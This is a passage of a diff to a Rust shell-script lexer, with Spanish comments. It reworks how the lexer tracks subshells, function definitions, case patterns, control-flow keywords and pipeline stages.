+                                    scope_cmds_len,
+                                );
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b'}') if w == "}" => {
+                            if !*in_double_bracket
+                                && group_cmd_pos.is_at_cmd_pos_for_group(
+                                    words,
+                                    words_quoted,
+                                    redirects,
+                                    false,
+                                )
+                            {
+                                close_weak_frame(
+                                    frames,
+                                    flow_frames,
+                                    CloseKind::Brace,
+                                    scope_cmds_len,
+                                    group_ranges,
+                                );
+                            }
+                            if flow_cmd_pos.is_at_cmd_pos(words, words_quoted, redirects)
+                                && let Some(start_idx) = brace_starts.pop()
+                            {
+                                *last_closed_group = Some(start_idx);
+                                closed_brace = true;
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b'i') if w == "if" => {
+                            if !*in_double_bracket
+                                && group_cmd_pos.is_at_cmd_pos_for_group(
+                                    words,
+                                    words_quoted,
+                                    redirects,
+                                    true,
+                                )
+                            {
+                                let is_func_body = *pending_func_def
+                                    || has_function_header_tail(words, words_quoted);
+                                let kind = if is_func_body {
+                                    GroupKind::Function
+                                } else {
+                                    GroupKind::If
+                                };
+                                open_weak_frame(
+                                    frames,
+                                    flow_frames,
+                                    arena,
+                                    kind,
+                                    CloseKind::Fi,
+                                    scope_cmds_len,
+                                );
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b'f') if w == "fi" => {
+                            if !*in_double_bracket
+                                && group_cmd_pos.is_at_cmd_pos_for_group(
+                                    words,
+                                    words_quoted,
+                                    redirects,
+                                    false,
+                                )
+                            {
+                                close_weak_frame(
+                                    frames,
+                                    flow_frames,
+                                    CloseKind::Fi,
+                                    scope_cmds_len,
+                                    group_ranges,
+                                );
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b'w' | b'u' | b'f' | b's')
+                            if matches!(w.as_str(), "while" | "until" | "for" | "select") =>
+                        {
+                            if !*in_double_bracket
+                                && group_cmd_pos.is_at_cmd_pos_for_group(
+                                    words,
+                                    words_quoted,
+                                    redirects,
+                                    true,
+                                )
+                            {
+                                let is_func_body = *pending_func_def
+                                    || has_function_header_tail(words, words_quoted);
+                                let kind = if is_func_body {
+                                    GroupKind::Function
+                                } else {
+                                    GroupKind::Loop
+                                };
+                                open_weak_frame(
+                                    frames,
+                                    flow_frames,
+                                    arena,
+                                    kind,
+                                    CloseKind::Done,
+                                    scope_cmds_len,
+                                );
+                            }
+                            *pending_func_def = false;
+                        }
+                        Some(b'd') if w == "done" => {
+                            if !*in_double_bracket
+                                && group_cmd_pos.is_at_cmd_pos_for_group(
+                                    words,
+                                    words_quoted,
+                                    redirects,
+                                    false,
+                                )
+                            {
+                                close_weak_frame(
+                                    frames,
+                                    flow_frames,
+                                    CloseKind::Done,
+                                    scope_cmds_len,
+                                    group_ranges,
+                                );
+                            }
+                            *pending_func_def = false;
+                        }
+                        _ => {
+                            *pending_func_def = false;
+                        }
                     }
+                } else {
+                    *case_header_cmd = false;
+                    *pending_func_def = false;
                 }
                 if !closed_brace {
                     *last_closed_group = None;
@@ -1563,33 +3033,113 @@ impl<'a> Lexer<'a> {
             }
         };
 
+        #[allow(clippy::too_many_arguments)]
         let flush_cmd = |term: Terminator,
+                         force_syntax_only: bool,
                          words: &mut Vec<String>,
                          words_quoted: &mut Vec<bool>,
                          redirects: &mut Vec<Redirect>,
                          scope_cmds: &mut Vec<SimpleCommand>,
                          pending_heredocs: &mut Vec<PendingHereDoc>,
                          pending_heredoc_assigned: &mut usize,
-                         last_closed_group: &mut Option<usize>| {
+                         last_closed_group: &mut Option<usize>,
+                         flow_cmd_pos: &mut CmdPosCursor,
+                         group_cmd_pos: &mut CmdPosCursor,
+                         case_header_cmd: &mut bool,
+                         pending_func_def: &mut bool,
+                         frames: &mut [ScopeFrame],
+                         flow_frames: &[usize],
+                         arena: &mut PipeArena| {
             let is_pipe = matches!(term, Terminator::Pipe | Terminator::PipeAnd);
+            let in_case_non_body = match flow_frames.last() {
+                Some(&idx) => frames[idx].in_case_non_body(),
+                None => false,
+            };
+            let top = frames.last_mut().expect("marco raíz");
+            if term == Terminator::Newline
+                && redirects.is_empty()
+                && !in_case_non_body
+                && has_function_header_tail(words, words_quoted)
+                && group_cmd_pos.is_at_cmd_pos_for_group(words, words_quoted, redirects, false)
+            {
+                *pending_func_def = true;
+            } else if term != Terminator::Newline || !words.is_empty() || !redirects.is_empty() {
+                *pending_func_def = false;
+            }
             if !words.is_empty() || !redirects.is_empty() {
+                let syntax_only = force_syntax_only
+                    || in_case_non_body
+                    || *case_header_cmd
+                    || is_syntax_only_cmd(words, words_quoted);
+                let (group, stage) = if syntax_only {
+                    (None, None)
+                } else {
+                    let pipe_id = match top.cur_pipe_id {
+                        Some(id) => id,
+                        None => top.ensure_pipe(arena),
+                    };
+                    top.stage_has_item = true;
+                    (
+                        top.group_id,
+                        Some(PipeStage {
+                            pipe_id,
+                            stage: top.cur_stage,
+                        }),
+                    )
+                };
                 let idx = scope_cmds.len();
                 words_quoted.clear();
+                if flow_cmd_pos.idx != 0 || flow_cmd_pos.in_time_opts || flow_cmd_pos.dead {
+                    *flow_cmd_pos = CmdPosCursor::DEFAULT;
+                }
+                if group_cmd_pos.idx != 0 || group_cmd_pos.in_time_opts || group_cmd_pos.dead {
+                    *group_cmd_pos = CmdPosCursor::DEFAULT;
+                }
                 scope_cmds.push(SimpleCommand {
                     words: std::mem::take(words),
                     redirects: std::mem::take(redirects),
                     terminator: term,
                     piped_to_next: is_pipe,
+                    piped_base: is_pipe,
+                    group,
+                    stage,
                 });
                 for ph in &mut pending_heredocs[*pending_heredoc_assigned..] {
                     ph.cmd_idx = Some(idx);
                 }
                 *pending_heredoc_assigned = pending_heredocs.len();
             }
+            *case_header_cmd = false;
+            if !in_case_non_body {
+                if is_pipe {
+                    if top.stage_has_item {
+                        let pipe_id = match top.cur_pipe_id {
+                            Some(id) => id,
+                            None => top.ensure_pipe(arena),
+                        };
+                        top.cur_stage = top.cur_stage.saturating_add(1);
+                        arena.advance_stage(pipe_id, top.cur_stage);
+                        top.stage_has_item = false;
+                    }
+                } else if matches!(
+                    term,
+                    Terminator::Semi
+                        | Terminator::Amp
+                        | Terminator::And
+                        | Terminator::Or
+                        | Terminator::DoubleSemi
+                        | Terminator::SemiAmp
+                        | Terminator::DoubleSemiAmp
+                ) || (term == Terminator::Newline && top.stage_has_item)
+                {
+                    top.reset_pipe();
+                }
+            }
             if is_pipe {
                 if let Some(start_idx) = last_closed_group.take() {
                     for cmd in &mut scope_cmds[start_idx..] {
                         cmd.piped_to_next = true;
+                        cmd.piped_base = true;
                     }
                 }
             } else if term != Terminator::RParen {
@@ -1618,9 +3168,16 @@ impl<'a> Lexer<'a> {
                         &redirects,
                         scope_cmds.len(),
                         &mut in_double_bracket,
-                        &mut open_groups,
+                        &mut frames,
+                        &mut flow_frames,
+                        &mut scope_group_ranges,
                         &mut brace_starts,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        self.arena,
                     );
                     self.pos += 1;
                 }
@@ -1635,12 +3192,20 @@ impl<'a> Lexer<'a> {
                         &redirects,
                         scope_cmds.len(),
                         &mut in_double_bracket,
-                        &mut open_groups,
+                        &mut frames,
+                        &mut flow_frames,
+                        &mut scope_group_ranges,
                         &mut brace_starts,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        self.arena,
                     );
                     flush_cmd(
                         Terminator::Newline,
+                        false,
                         &mut words,
                         &mut words_quoted,
                         &mut redirects,
@@ -1648,6 +3213,13 @@ impl<'a> Lexer<'a> {
                         &mut pending_heredocs,
                         &mut pending_heredoc_assigned,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        &mut frames,
+                        &flow_frames,
+                        self.arena,
                     );
                     in_double_bracket = false;
                     extglob_depth = 0;
@@ -1717,22 +3289,22 @@ impl<'a> Lexer<'a> {
                         &redirects,
                         scope_cmds.len(),
                         &mut in_double_bracket,
-                        &mut open_groups,
+                        &mut frames,
+                        &mut flow_frames,
+                        &mut scope_group_ranges,
                         &mut brace_starts,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        self.arena,
                     );
                     let term = self.read_semi_op();
-                    if matches!(
-                        term,
-                        Terminator::DoubleSemi | Terminator::SemiAmp | Terminator::DoubleSemiAmp
-                    ) && let Some(OpenGroup::Case(state @ CaseState::InBody)) =
-                        open_groups.last_mut()
-                    {
-                        *state = CaseState::ExpectPatternStart;
-                    }
                     in_double_bracket = false;
                     flush_cmd(
                         term,
+                        false,
                         &mut words,
                         &mut words_quoted,
                         &mut redirects,
@@ -1740,7 +3312,30 @@ impl<'a> Lexer<'a> {
                         &mut pending_heredocs,
                         &mut pending_heredoc_assigned,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        &mut frames,
+                        &flow_frames,
+                        self.arena,
                     );
+                    if matches!(
+                        term,
+                        Terminator::DoubleSemi | Terminator::SemiAmp | Terminator::DoubleSemiAmp
+                    ) && let Some(&flow_idx) = flow_frames.last()
+                        && frames[flow_idx].case_state == Some(CaseState::InBody)
+                    {
+                        truncate_frames(
+                            &mut frames,
+                            flow_idx + 1,
+                            scope_cmds.len(),
+                            &mut scope_group_ranges,
+                        );
+                        frames[flow_idx].weak_counts = [0; 3];
+                        frames[flow_idx].case_state = Some(CaseState::ExpectPatternStart);
+                        frames[flow_idx].reset_pipe();
+                    }
                 }
                 // `|` y `|&` y `||`.
                 b'|' => {
@@ -1753,13 +3348,21 @@ impl<'a> Lexer<'a> {
                         &redirects,
                         scope_cmds.len(),
                         &mut in_double_bracket,
-                        &mut open_groups,
+                        &mut frames,
+                        &mut flow_frames,
+                        &mut scope_group_ranges,
                         &mut brace_starts,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        self.arena,
                     );
                     let term = self.read_pipe_op();
                     flush_cmd(
                         term,
+                        false,
                         &mut words,
                         &mut words_quoted,
                         &mut redirects,
@@ -1767,6 +3370,13 @@ impl<'a> Lexer<'a> {
                         &mut pending_heredocs,
                         &mut pending_heredoc_assigned,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        &mut frames,
+                        &flow_frames,
+                        self.arena,
                     );
                 }
                 // `&`, `&&`, `&>`, `&>>`.
@@ -1780,9 +3390,16 @@ impl<'a> Lexer<'a> {
                         &redirects,
                         scope_cmds.len(),
                         &mut in_double_bracket,
-                        &mut open_groups,
+                        &mut frames,
+                        &mut flow_frames,
+                        &mut scope_group_ranges,
                         &mut brace_starts,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        self.arena,
                     );
                     let next = self.skip_continuations_at(self.pos + 1);
                     if self.bytes.get(next) == Some(&b'>') && !in_double_bracket {
@@ -1805,6 +3422,7 @@ impl<'a> Lexer<'a> {
                         let term = self.read_amp_op();
                         flush_cmd(
                             term,
+                            false,
                             &mut words,
                             &mut words_quoted,
                             &mut redirects,
@@ -1812,20 +3430,28 @@ impl<'a> Lexer<'a> {
                             &mut pending_heredocs,
                             &mut pending_heredoc_assigned,
                             &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            &mut frames,
+                            &flow_frames,
+                            self.arena,
                         );
                     }
                 }
                 // `(` y `((…))`.
                 b'(' => {
+                    saw_paren_term = true;
                     // Patrón de `case` abierto opcionalmente con `(`: `case x in (x) ...`.
                     if !in_word
-                        && let Some(OpenGroup::Case(state @ CaseState::ExpectPatternStart)) =
-                            open_groups.last_mut()
+                        && let Some(&flow_idx) = flow_frames.last()
+                        && frames[flow_idx].case_state == Some(CaseState::ExpectPatternStart)
                     {
-                        *state = CaseState::InPattern;
                         self.pos += 1;
                         flush_cmd(
                             Terminator::LParen,
+                            true,
                             &mut words,
                             &mut words_quoted,
                             &mut redirects,
@@ -1833,7 +3459,15 @@ impl<'a> Lexer<'a> {
                             &mut pending_heredocs,
                             &mut pending_heredoc_assigned,
                             &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            &mut frames,
+                            &flow_frames,
+                            self.arena,
                         );
+                        frames[flow_idx].case_state = Some(CaseState::InPattern);
                         continue;
                     }
                     let is_extglob = in_word
@@ -1851,6 +3485,7 @@ impl<'a> Lexer<'a> {
                                 // D8: al cerrarse `((…))` termina el comando.
                                 flush_cmd(
                                     Terminator::RParen,
+                                    false,
                                     &mut words,
                                     &mut words_quoted,
                                     &mut redirects,
@@ -1858,6 +3493,13 @@ impl<'a> Lexer<'a> {
                                     &mut pending_heredocs,
                                     &mut pending_heredoc_assigned,
                                     &mut last_closed_group,
+                                    &mut flow_cmd_pos,
+                                    &mut group_cmd_pos,
+                                    &mut case_header_cmd,
+                                    &mut pending_func_def,
+                                    &mut frames,
+                                    &flow_frames,
+                                    self.arena,
                                 );
                                 continue;
                             }
@@ -1877,16 +3519,97 @@ impl<'a> Lexer<'a> {
                         &redirects,
                         scope_cmds.len(),
                         &mut in_double_bracket,
-                        &mut open_groups,
+                        &mut frames,
+                        &mut flow_frames,
+                        &mut scope_group_ranges,
                         &mut brace_starts,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        self.arena,
                     );
+                    let in_case_non_body = flow_frames
+                        .last()
+                        .is_some_and(|&idx| frames[idx].in_case_non_body());
+                    // Encabezado de función `<nombre>()` o `function <nombre>()`: no apila una
+                    // subshell vacía y marca el cuerpo siguiente como `GroupKind::Function`.
+                    let is_func_parens = !is_extglob
+                        && !in_case_non_body
+                        && !in_double_bracket
+                        && redirects.is_empty()
+                        && self.peek_empty_parens()
+                        && !words.is_empty()
+                        && ((has_function_header_tail(&words, &words_quoted)
+                            && group_cmd_pos.is_at_cmd_pos_for_group(
+                                &words,
+                                &words_quoted,
+                                &redirects,
+                                false,
+                            ))
+                            || (!words_quoted[words.len() - 1]
+                                && is_valid_func_name(&words[words.len() - 1])
+                                && is_at_cmd_pos_for_group(
+                                    &words[..words.len() - 1],
+                                    &words_quoted[..words.len() - 1],
+                                    &redirects,
+                                    false,
+                                )));
+                    if is_func_parens {
+                        self.pos += 1;
+                        flush_cmd(
+                            Terminator::LParen,
+                            true,
+                            &mut words,
+                            &mut words_quoted,
+                            &mut redirects,
+                            &mut scope_cmds,
+                            &mut pending_heredocs,
+                            &mut pending_heredoc_assigned,
+                            &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            &mut frames,
+                            &flow_frames,
+                            self.arena,
+                        );
+                        pending_func_def = true;
+                        pending_func_rparen = true;
+                        continue;
+                    }
                     if is_extglob {
                         extglob_depth += 1;
+                    }
+                    let prefix_before_subshell = !is_extglob
+                        && !in_case_non_body
+                        && !words.is_empty()
+                        && group_cmd_pos.is_at_cmd_pos_for_group(
+                            &words,
+                            &words_quoted,
+                            &redirects,
+                            true,
+                        );
+                    let func_body_subshell = !is_extglob
+                        && !in_case_non_body
+                        && !in_double_bracket
+                        && (pending_func_def
+                            || (has_function_header_tail(&words, &words_quoted)
+                                && group_cmd_pos.is_at_cmd_pos_for_group(
+                                    &words,
+                                    &words_quoted,
+                                    &redirects,
+                                    false,
+                                )));
+                    if func_body_subshell {
+                        pending_func_def = false;
                     }
                     self.pos += 1;
                     flush_cmd(
                         Terminator::LParen,
+                        prefix_before_subshell,
                         &mut words,
                         &mut words_quoted,
                         &mut redirects,
@@ -1894,13 +3617,32 @@ impl<'a> Lexer<'a> {
                         &mut pending_heredocs,
                         &mut pending_heredoc_assigned,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        &mut frames,
+                        &flow_frames,
+                        self.arena,
                     );
-                    open_groups.push(OpenGroup::Subshell {
-                        start_idx: scope_cmds.len(),
-                    });
+                    let kind = if func_body_subshell {
+                        GroupKind::Function
+                    } else {
+                        GroupKind::Subshell
+                    };
+                    open_flow_frame(
+                        &mut frames,
+                        &mut flow_frames,
+                        self.arena,
+                        kind,
+                        CloseKind::RParen,
+                        None,
+                        scope_cmds.len(),
+                    );
                 }
                 // `)`.
                 b')' => {
+                    saw_paren_term = true;
                     flush_word(
                         &mut word,
                         &mut in_word,
@@ -1910,74 +3652,153 @@ impl<'a> Lexer<'a> {
                         &redirects,
                         scope_cmds.len(),
                         &mut in_double_bracket,
-                        &mut open_groups,
+                        &mut frames,
+                        &mut flow_frames,
+                        &mut scope_group_ranges,
                         &mut brace_starts,
                         &mut last_closed_group,
+                        &mut flow_cmd_pos,
+                        &mut group_cmd_pos,
+                        &mut case_header_cmd,
+                        &mut pending_func_def,
+                        self.arena,
                     );
                     extglob_depth = extglob_depth.saturating_sub(1);
-                    match open_groups.last_mut() {
-                        Some(OpenGroup::Case(state @ CaseState::InPattern)) => {
-                            // `)` de un patrón de `case`: nunca cierra una subshell ni `$(…)`.
-                            *state = CaseState::InBody;
-                            self.pos += 1;
-                            flush_cmd(
-                                Terminator::RParen,
-                                &mut words,
-                                &mut words_quoted,
-                                &mut redirects,
-                                &mut scope_cmds,
-                                &mut pending_heredocs,
-                                &mut pending_heredoc_assigned,
-                                &mut last_closed_group,
-                            );
+                    if pending_func_rparen {
+                        pending_func_rparen = false;
+                        self.pos += 1;
+                        flush_cmd(
+                            Terminator::RParen,
+                            true,
+                            &mut words,
+                            &mut words_quoted,
+                            &mut redirects,
+                            &mut scope_cmds,
+                            &mut pending_heredocs,
+                            &mut pending_heredoc_assigned,
+                            &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            &mut frames,
+                            &flow_frames,
+                            self.arena,
+                        );
+                        pending_func_def = true;
+                        continue;
+                    }
+                    if let Some(&flow_idx) = flow_frames.last()
+                        && frames[flow_idx].case_state == Some(CaseState::InPattern)
+                    {
+                        // `)` de un patrón de `case`: nunca cierra una subshell ni `$(…)`.
+                        // Volcamos el patrón antes de pasar a `InBody` para que quede sin etapa.
+                        self.pos += 1;
+                        flush_cmd(
+                            Terminator::RParen,
+                            true,
+                            &mut words,
+                            &mut words_quoted,
+                            &mut redirects,
+                            &mut scope_cmds,
+                            &mut pending_heredocs,
+                            &mut pending_heredoc_assigned,
+                            &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            &mut frames,
+                            &flow_frames,
+                            self.arena,
+                        );
+                        truncate_frames(
+                            &mut frames,
+                            flow_idx + 1,
+                            scope_cmds.len(),
+                            &mut scope_group_ranges,
+                        );
+                        frames[flow_idx].weak_counts = [0; 3];
+                        frames[flow_idx].case_state = Some(CaseState::InBody);
+                        frames[flow_idx].reset_pipe();
+                    } else if let Some(&flow_idx) = flow_frames.last()
+                        && frames[flow_idx].close == CloseKind::RParen
+                    {
+                        // Volcamos el último comando de la subshell ANTES de desapilar su marco
+                        // (y descartamos cualquier marco de anotación sin cerrar que haya quedado
+                        // encima).
+                        self.pos += 1;
+                        flush_cmd(
+                            Terminator::RParen,
+                            false,
+                            &mut words,
+                            &mut words_quoted,
+                            &mut redirects,
+                            &mut scope_cmds,
+                            &mut pending_heredocs,
+                            &mut pending_heredoc_assigned,
+                            &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            &mut frames,
+                            &flow_frames,
+                            self.arena,
+                        );
+                        flow_frames.pop();
+                        let start_cmd_idx = frames[flow_idx].start_cmd_idx;
+                        truncate_frames(
+                            &mut frames,
+                            flow_idx,
+                            scope_cmds.len(),
+                            &mut scope_group_ranges,
+                        );
+                        if start_cmd_idx < scope_cmds.len() {
+                            last_closed_group = Some(start_cmd_idx);
                         }
-                        Some(OpenGroup::Subshell { .. }) => {
-                            let Some(OpenGroup::Subshell { start_idx }) = open_groups.pop() else {
-                                unreachable!();
-                            };
-                            self.pos += 1;
-                            flush_cmd(
-                                Terminator::RParen,
-                                &mut words,
-                                &mut words_quoted,
-                                &mut redirects,
-                                &mut scope_cmds,
-                                &mut pending_heredocs,
-                                &mut pending_heredoc_assigned,
-                                &mut last_closed_group,
-                            );
-                            if start_idx < scope_cmds.len() {
-                                last_closed_group = Some(start_idx);
-                            }
-                        }
-                        None if stop_on_rparen => {
-                            flush_cmd(
-                                Terminator::End,
-                                &mut words,
-                                &mut words_quoted,
-                                &mut redirects,
-                                &mut scope_cmds,
-                                &mut pending_heredocs,
-                                &mut pending_heredoc_assigned,
-                                &mut last_closed_group,
-                            );
-                            self.pos += 1;
-                            closed_rparen = true;
-                            break;
-                        }
-                        _ => {
-                            self.pos += 1;
-                            flush_cmd(
-                                Terminator::RParen,
-                                &mut words,
-                                &mut words_quoted,
-                                &mut redirects,
-                                &mut scope_cmds,
-                                &mut pending_heredocs,
-                                &mut pending_heredoc_assigned,
-                                &mut last_closed_group,
-                            );
-                        }
+                    } else if stop_on_rparen && flow_frames.is_empty() {
+                        flush_cmd(
+                            Terminator::End,
+                            false,
+                            &mut words,
+                            &mut words_quoted,
+                            &mut redirects,
+                            &mut scope_cmds,
+                            &mut pending_heredocs,
+                            &mut pending_heredoc_assigned,
+                            &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            &mut frames,
+                            &flow_frames,
+                            self.arena,
+                        );
+                        self.pos += 1;
+                        closed_rparen = true;
+                        break;
+                    } else {
+                        self.pos += 1;
+                        flush_cmd(
+                            Terminator::RParen,
+                            false,
+                            &mut words,
+                            &mut words_quoted,
+                            &mut redirects,
+                            &mut scope_cmds,
+                            &mut pending_heredocs,
+                            &mut pending_heredoc_assigned,
+                            &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            &mut frames,
+                            &flow_frames,
+                            self.arena,
+                        );
                     }
                 }
                 // `<` y `>`: sustituciones de proceso `<(…)` / `>(…)`, o redirecciones (salvo en `[[ … ]]`).
@@ -1996,9 +3817,16 @@ impl<'a> Lexer<'a> {
                                 &redirects,
                                 scope_cmds.len(),
                                 &mut in_double_bracket,
-                                &mut open_groups,
+                                &mut frames,
+                                &mut flow_frames,
+                                &mut scope_group_ranges,
                                 &mut brace_starts,
                                 &mut last_closed_group,
+                                &mut flow_cmd_pos,
+                                &mut group_cmd_pos,
+                                &mut case_header_cmd,
+                                &mut pending_func_def,
+                                self.arena,
                             );
                         } else {
                             flush_word(
@@ -2010,9 +3838,16 @@ impl<'a> Lexer<'a> {
                                 &redirects,
                                 scope_cmds.len(),
                                 &mut in_double_bracket,
-                                &mut open_groups,
+                                &mut frames,
+                                &mut flow_frames,
+                                &mut scope_group_ranges,
                                 &mut brace_starts,
                                 &mut last_closed_group,
+                                &mut flow_cmd_pos,
+                                &mut group_cmd_pos,
+                                &mut case_header_cmd,
+                                &mut pending_func_def,
+                                self.arena,
                             );
                             in_word = true;
                             word.push(b as char);
@@ -2049,9 +3884,16 @@ impl<'a> Lexer<'a> {
                             &redirects,
                             scope_cmds.len(),
                             &mut in_double_bracket,
-                            &mut open_groups,
+                            &mut frames,
+                            &mut flow_frames,
+                            &mut scope_group_ranges,
                             &mut brace_starts,
                             &mut last_closed_group,
+                            &mut flow_cmd_pos,
+                            &mut group_cmd_pos,
+                            &mut case_header_cmd,
+                            &mut pending_func_def,
+                            self.arena,
                         );
                         None
                     };
@@ -2087,12 +3929,20 @@ impl<'a> Lexer<'a> {
                 &redirects,
                 scope_cmds.len(),
                 &mut in_double_bracket,
-                &mut open_groups,
+                &mut frames,
+                &mut flow_frames,
+                &mut scope_group_ranges,
                 &mut brace_starts,
                 &mut last_closed_group,
+                &mut flow_cmd_pos,
+                &mut group_cmd_pos,
+                &mut case_header_cmd,
+                &mut pending_func_def,
+                self.arena,
             );
             flush_cmd(
                 Terminator::End,
+                false,
                 &mut words,
                 &mut words_quoted,
                 &mut redirects,
@@ -2100,7 +3950,68 @@ impl<'a> Lexer<'a> {
                 &mut pending_heredocs,
                 &mut pending_heredoc_assigned,
                 &mut last_closed_group,
+                &mut flow_cmd_pos,
+                &mut group_cmd_pos,
+                &mut case_header_cmd,
+                &mut pending_func_def,
+                &mut frames,
+                &flow_frames,
+                self.arena,
             );
+        }
+
+        // Registrar rangos de marcos abiertos al terminar el ámbito y ampliar `piped_to_next` con
+        // el grafo de etapas y grupos (sin retirar la base de `is_pipe`/`brace_starts`/
+        // `last_closed_group`: solo agrega `|=`).
+        truncate_frames(&mut frames, 1, scope_cmds.len(), &mut scope_group_ranges);
+        if !scope_group_ranges.is_empty() || saw_paren_term {
+            for cmd in &mut scope_cmds {
+                if !cmd.piped_to_next
+                    && let Some(st) = cmd.stage
+                    && st.stage + 1 < self.arena.pipe_stages[st.pipe_id as usize]
+                {
+                    cmd.piped_to_next = true;
+                }
+            }
+        }
+        if !scope_group_ranges.is_empty() && !scope_cmds.is_empty() {
+            let group_count = self.arena.groups.len().saturating_sub(base_group_id);
+            let mut group_piped = vec![false; group_count];
+            for offset in 0..group_count {
+                let g = self.arena.groups[base_group_id + offset];
+                let stage_piped = self
+                    .arena
+                    .pipe_stages
+                    .get(g.stage.pipe_id as usize)
+                    .is_some_and(|&stages| g.stage.stage + 1 < stages);
+                let parent_piped = g
+                    .parent
+                    .and_then(|p| (p as usize).checked_sub(base_group_id))
+                    .is_some_and(|po| group_piped[po]);
+                group_piped[offset] = stage_piped || parent_piped;
+            }
+            let mut diff = vec![0i32; scope_cmds.len() + 1];
+            let mut any_range = false;
+            for (gid, start, end) in scope_group_ranges {
+                if let Some(offset) = (gid as usize).checked_sub(base_group_id)
+                    && group_piped.get(offset).copied().unwrap_or(false)
+                    && start < end
+                    && end <= scope_cmds.len()
+                {
+                    diff[start] += 1;
+                    diff[end] -= 1;
+                    any_range = true;
+                }
+            }
+            if any_range {
+                let mut active = 0i32;
+                for (idx, cmd) in scope_cmds.iter_mut().enumerate() {
+                    active += diff[idx];
+                    if active > 0 {
+                        cmd.piped_to_next = true;
+                    }
+                }
+            }
         }
 
         out.extend(scope_cmds);
@@ -2233,6 +4144,7 @@ impl<'a> Lexer<'a> {
                 target: delim.clone(),
                 heredoc: None,
                 synthetic: false,
+                exact_only: false,
             });
             pending_heredocs.push(PendingHereDoc {
                 cmd_idx: None,
@@ -2249,6 +4161,7 @@ impl<'a> Lexer<'a> {
                 target,
                 heredoc: None,
                 synthetic: false,
+                exact_only: false,
             });
         }
     }
@@ -2775,6 +4688,7 @@ impl<'a> Lexer<'a> {
             self.ambiguous,
             self.budget,
             None,
+            self.arena,
         );
         sub.parse_scope(false, deferred_cmds);
         word.push_str("$(...)");
@@ -3062,6 +4976,7 @@ impl<'a> Lexer<'a> {
                     self.ambiguous,
                     self.budget,
                     Some(&mut seen_subs),
+                    self.arena,
                 );
                 sub.parse_scope(false, deferred_cmds);
             }
@@ -3077,6 +4992,7 @@ impl<'a> Lexer<'a> {
                     self.ambiguous,
                     self.budget,
                     Some(&mut seen_subs),
+                    self.arena,
                 );
                 sub.parse_scope(false, deferred_cmds);
             }
@@ -3093,6 +5009,7 @@ impl<'a> Lexer<'a> {
                     self.ambiguous,
                     self.budget,
                     Some(&mut seen_subs),
+                    self.arena,
                 );
                 sub.scan_raw_substitutions_range(0, body.len(), deferred_cmds);
             }
@@ -3264,10 +5181,354 @@ impl<'a> Lexer<'a> {
     }
 }
 
-/// Verdadero si no hubo redirecciones delante y `words` solo contiene prefijos compuestos sin
-/// comillas que dejan la siguiente palabra en posición de comando (`if`, `then`, `do`,
-/// `for <var> do`, `select <var> do`, `time [-p]`, `function <name>`, `coproc [name]`, `{`, `}`,
-/// `fi`, `done`, `esac`, `!`, etc.).
+fn is_shell_ident(word: &str) -> bool {
+    let bytes = word.as_bytes();
+    !bytes.is_empty()
+        && (bytes[0].is_ascii_alphabetic() || bytes[0] == b'_')
+        && bytes[1..]
+            .iter()
+            .all(|&b| b.is_ascii_alphanumeric() || b == b'_')
+}
+
+fn is_valid_func_name(word: &str) -> bool {
+    !word.is_empty()
+        && !word.contains('=')
+        && !matches!(
+            word,
+            "if" | "then"
+                | "else"
+                | "elif"
+                | "fi"
+                | "do"
+                | "done"
+                | "case"
+                | "esac"
+                | "while"
+                | "until"
+                | "for"
+                | "select"
+                | "in"
+                | "function"
+                | "time"
+                | "coproc"
+                | "{"
+                | "}"
+                | "!"
+                | "[["
+                | "]]"
+        )
+}
+
+/// Cursor incremental monotónico para consultar `is_at_cmd_pos` o `is_at_cmd_pos_for_group` en
+/// O(1) amortizado por palabra sin reescanear el prefijo de `words`.
+///
+/// Invariante: `idx` solo avanza sobre prefijos cuya decisión ya no puede cambiar al agregar
